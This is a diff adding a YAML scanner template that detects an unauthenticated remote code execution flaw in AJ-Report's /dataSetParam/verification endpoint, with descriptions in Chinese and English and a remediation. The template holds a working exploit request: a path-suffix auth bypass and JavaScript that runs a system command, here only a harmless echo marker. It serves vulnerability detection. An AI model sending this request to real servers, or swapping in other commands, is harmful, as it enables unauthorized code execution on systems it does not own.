@@ -1,0 +1,63 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-ajreport-datasetparam-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /dataSetParam/verification;swagger-ui/
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"ParamName":"","paramDesc":"","paramType":"","sampleItem":"1","mandatory":true,"requiredFlag":1,"validationRules":"function verification(data){a = new java.lang.ProcessBuilder(\"echo ts7f3a9c2e8b1d4p6\").start().getInputStream();r=new java.io.BufferedReader(new java.io.InputStreamReader(a));ss='''';while((line = r.readLine()) != null){ss+=line};return ss;}"}'
+    AdditionalParams: ''
+    Remark: 借 swagger-ui 后缀绕过鉴权，validationRules 传入 JS 函数，函数体执行 echo 固定标记回显
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: AJ-Report
+Lang: [java]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AJ-Report 数据大屏 dataSetParam/verification 远程代码执行（回显验证）
+    Description: |
+      AJ-Report（v1.4.0 及附近版本）数据集参数校验接口 /dataSetParam/verification 存在鉴权绕过
+      （路径加 ;swagger-ui/ 后缀绕过过滤器），接口将 validationRules 字段内容作为 JavaScript
+      引擎脚本执行，脚本可通过 java.lang.ProcessBuilder 执行系统命令。
+      判定依据（命令回显固定标记）：payload 仅执行 echo ts7f3a9c2e8b1d4p6 并把输出作为函数返回值，
+      只有脚本真的被执行、响应包含固定标记 ts7f3a9c2e8b1d4p6 才判定漏洞，误报率极低。
+      已知边界：需要目标 Java 进程有执行 echo 的权限；不支持命令无回显的部署形态。
+    Solution: |
+      升级 AJ-Report 至官方修复版本；对 verification 接口做鉴权，禁止把用户输入作为脚本执行。
+  en:
+    Name: AJ-Report dataSetParam/verification Remote Code Execution (Echo Verify)
+    Description: |
+      The /dataSetParam/verification endpoint of AJ-Report (around v1.4.0) allows auth bypass by
+      appending a ;swagger-ui/ suffix, and the validationRules field is executed as JavaScript,
+      enabling command execution via java.lang.ProcessBuilder.
+      Detection (fixed-marker echo): the payload only runs `echo ts7f3a9c2e8b1d4p6` and returns the
+      output; a hit requires the response to contain the marker, so false positives are minimal.
+      Known limits: requires the Java process to be able to run echo; no-echo deployments are not
+      covered.
+    Solution: |
+      Upgrade AJ-Report to the patched release; enforce auth on the verification endpoint and never
+      evaluate user input as script.
